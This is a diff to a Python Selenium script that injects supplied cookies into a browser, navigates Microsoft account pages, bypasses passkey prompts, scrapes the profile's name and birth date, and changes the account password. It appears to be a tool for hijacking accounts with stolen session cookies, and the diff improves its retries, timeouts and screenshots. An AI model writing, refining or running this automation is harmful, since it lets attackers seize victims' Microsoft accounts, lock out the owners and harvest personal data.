@@ -24,9 +24,9 @@ PROOFS_URL = "https://account.live.com/proofs/manage"
 PROFILE_URL = "https://account.microsoft.com/profile"
 LOGIN_URL = "https://login.live.com/"
 
-# account.microsoft.com is only used for name/dob/region; it is routinely
-# unreachable from some hosts, so it gets a short leash and never blocks
-PROFILE_LOAD_TIMEOUT = 15
+# account.microsoft.com is only used for name/dob/region and is the one host
+# that keeps dropping connections; short leash, and never fatal
+PROFILE_LOAD_TIMEOUT = 12
 MAIN_LOAD_TIMEOUT = 45
 
 HOSTS = (
@@ -43,7 +43,6 @@ CHOOSER_SELECTORS = (
 EMAIL_SELECTORS = ("#usernameEntry", "#i0116", "input[name='loginfmt']", "input[type='email']")
 PROMPT_LABELS = ("Yes", "Continue", "Stay signed in", "Next")
 
-# the passkey / phone interstitial has no password box and blocks everything
 FIDO_URL_MARKERS = ("bridge/fido", "/fido")
 FIDO_TITLE_MARKERS = ("get your phone ready", "sign in with your phone")
 FIDO_ESCAPES = (
@@ -130,16 +129,12 @@ def normalize(cookie, now):
                 stamp = None
             if stamp and stamp > now:
                 out["expiry"] = stamp
-            # stale or zero -> leave the key off so it is sent as a session cookie
             continue
         if key in ("secure", "httpOnly"):
             val = bool(val)
         out[key] = val
 
     if out.get("name", "").startswith("__Host-"):
-        # __Host- must be host-only, so it has to be added on the host that owns
-        # it (account.live.com). host_for() buckets .live.com there, and dropping
-        # the domain keeps Selenium from rewriting it as a domain cookie.
         out.pop("domain", None)
         out["path"] = "/"
         out["secure"] = True
@@ -182,7 +177,6 @@ def _visible_password_fields(driver):
 
 
 def _wait_fields(driver, timeout=8):
-    """Poll until at least two password fields are up, then return what we have."""
     deadline = time.time() + timeout
     fields = _visible_password_fields(driver)
     while time.time() < deadline and len(fields) < 2:
@@ -192,7 +186,6 @@ def _wait_fields(driver, timeout=8):
 
 
 def _wait_ready(driver, timeout=20):
-    """Let the SPA finish booting before we start counting elements."""
     deadline = time.time() + timeout
     while time.time() < deadline:
         try:
@@ -226,7 +219,6 @@ def _is_net_error(driver):
 
 
 def _escape_fido(driver):
-    """Get off the passkey interstitial and back onto a password page."""
     if not _is_fido(driver):
         return False
     for label in FIDO_ESCAPES:
@@ -249,7 +241,6 @@ def _escape_fido(driver):
                     continue
         except WebDriverException:
             continue
-    # bridge JS dead (login.microsoft.com unreachable) -> hard reset to sign-in
     try:
         driver.get(LOGIN_URL)
         _wait_ready(driver, 15)
@@ -260,7 +251,6 @@ def _escape_fido(driver):
 
 
 def _goto(driver, url, tries=2, ready=20, load_timeout=MAIN_LOAD_TIMEOUT):
-    """Navigate with a bounded page-load timeout and retries on network errors."""
     try:
         driver.set_page_load_timeout(load_timeout)
     except WebDriverException:
@@ -303,12 +293,6 @@ def _submit_email(driver, email):
 
 
 def _settle(driver, email, timeout=25):
-    """Clear pickers, consent prompts, fido bridges and sign-in forms.
-
-    Returns "form" on a usable password field, "done" once the change landed,
-    "fido" if we are parked on the passkey interstitial, "net" on a dead page,
-    "timeout" otherwise.
-    """
     deadline = time.time() + timeout
     tried_email = False
 
@@ -329,7 +313,6 @@ def _settle(driver, email, timeout=25):
             return "fido"
 
         if any(marker in source for marker in NET_ERROR_MARKERS):
-            # nothing to click on an error page; don't burn the whole timeout
             return "net"
 
         clicked = False
@@ -411,15 +394,16 @@ def _profile(driver):
     return info
 
 
-def _scrape_profile(driver, info):
-    """Best-effort only — account.microsoft.com is often unreachable."""
-    if info.get("name"):
-        return
-    if not _goto(driver, PROFILE_URL, tries=1, ready=10, load_timeout=PROFILE_LOAD_TIMEOUT):
-        print("[cookies] profile unreachable, continuing without it")
-        return
+def _scrape_profile(driver, info, dead):
+    """Best effort. Returns True if the host is unusable and should be skipped."""
+    if info.get("name") or dead:
+        return dead
+    if not _goto(driver, PROFILE_URL, tries=1, ready=8, load_timeout=PROFILE_LOAD_TIMEOUT):
+        print("[cookies] profile unreachable, will not retry")
+        return True
     _settle(driver, info["email"], timeout=8)
     info.update(_profile(driver))
+    return False
 
 
 def _submit(driver, last_field):
@@ -468,7 +452,6 @@ def _screenshot(driver, uid):
 
 
 def _diag(driver, uid):
-    """Log where we actually got stuck, then capture that frame."""
     url, title = _page(driver)
     print(f"[cookies] stuck on {url!r} title={title!r} fido={_is_fido(driver)} "
           f"net={_is_net_error(driver)}")
@@ -503,8 +486,6 @@ def change_password_with_cookies(cookie_text, new_password, uid=0):
 
     driver = create_driver()
     try:
-        # each cookie must be added on the origin that owns it, otherwise the
-        # browser rewrites the domain and account.live.com never sees it
         for host, group in _buckets(cookies).items():
             try:
                 driver.get(host)
@@ -523,11 +504,9 @@ def change_password_with_cookies(cookie_text, new_password, uid=0):
         fields = []
         saw_fido = False
         saw_net = False
+        profile_dead = False
 
         for attempt in range(3):
-            # /proofs/manage mints the account.live.com proof session; going
-            # straight to /password/Change without it lands on a proof page
-            # with no password fields at all
             _goto(driver, PROOFS_URL, tries=1, ready=12)
             _settle(driver, email, timeout=10)
             if _is_fido(driver):
@@ -535,26 +514,22 @@ def change_password_with_cookies(cookie_text, new_password, uid=0):
                 _escape_fido(driver)
 
             loaded = _goto(driver, CHANGE_URL, tries=2, ready=20)
-            if not loaded or _is_net_error(driver):
+            change_ok = loaded and not _is_net_error(driver)
+            if not change_ok:
                 saw_net = True
-                # nothing renders on a dead page, retry straight away
-                loaded = _goto(driver, CHANGE_URL, tries=1, ready=20)
-                if _is_net_error(driver):
-                    print("[cookies] change page unreachable this attempt")
-                    _diag(driver, uid)
-                    continue
+                _diag(driver, uid)
 
-            state = _settle(driver, email)
+            state = _settle(driver, email) if change_ok else "net"
             if state == "fido":
                 saw_fido = True
             if state == "net":
                 saw_net = True
-            fields = _wait_fields(driver, 8)
-            print(f"[cookies] attempt {attempt + 1}/3 state={state} fields={len(fields)}")
+            fields = _wait_fields(driver, 8) if change_ok else []
+            print(f"[cookies] attempt {attempt + 1}/3 change_ok={change_ok} "
+                  f"state={state} fields={len(fields)}")
             if fields or state == "done":
                 break
 
-            # bounced to the password box after the bridge -> old password needed
             if _on_signin_page(driver) and _visible_password_fields(driver):
                 return {"error": "current_password_required",
                         "screenshot": _diag(driver, uid), **info}
@@ -565,17 +540,22 @@ def change_password_with_cookies(cookie_text, new_password, uid=0):
                 if fields:
                     break
 
-            _diag(driver, uid)
-            _scrape_profile(driver, info)
+            # screenshot the change page BEFORE wandering off to the profile
+            shot = _diag(driver, uid)
+            profile_dead = _scrape_profile(driver, info, profile_dead)
             if info.get("name"):
                 print(f"[cookies] session alive ({info['name']}), retrying")
             time.sleep(2)
 
+            # come back to the change page so the next attempt and the final
+            # screenshot are not taken on an account.microsoft.com error page
+            if change_ok:
+                _goto(driver, CHANGE_URL, tries=1, ready=15)
+
         if not fields:
             shot = _diag(driver, uid)
-            _scrape_profile(driver, info)
+            profile_dead = _scrape_profile(driver, info, profile_dead)
             if info.get("name"):
-                # session is provably alive, we just never got the form
                 return {"error": "form_not_found", "screenshot": shot, **info}
             if saw_net or _is_net_error(driver):
                 return {"error": "network", "screenshot": shot, **info}
@@ -583,8 +563,6 @@ def change_password_with_cookies(cookie_text, new_password, uid=0):
                 return {"error": "fido_bridge", "screenshot": shot, **info}
             return {"error": "session_invalid", "screenshot": shot, **info}
 
-        # a single box on the change page is the current-password prompt;
-        # a single box on sign-in means we got bounced back to auth
         if len(fields) == 1:
             error = "current_password_required" if _on_change_page(driver) else "session_invalid"
             return {"error": error, "screenshot": _diag(driver, uid), **info}
